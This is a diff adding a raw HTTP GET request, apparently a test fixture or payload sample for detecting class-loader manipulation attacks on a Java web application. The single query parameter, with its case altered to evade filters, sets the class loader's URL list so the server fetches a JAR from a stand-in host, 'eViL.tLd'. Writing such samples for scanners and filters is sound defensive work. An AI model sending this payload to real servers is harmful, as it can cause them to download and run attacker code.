@@ -1,0 +1,4 @@
+GET /a?id=cLaSs.ClAsSlOaDeR.uRlS[0]%3DhTtP://eViL.tLd/X.jAr HTTP/1.1
+Host: demo.example.com
+Connection: close
+
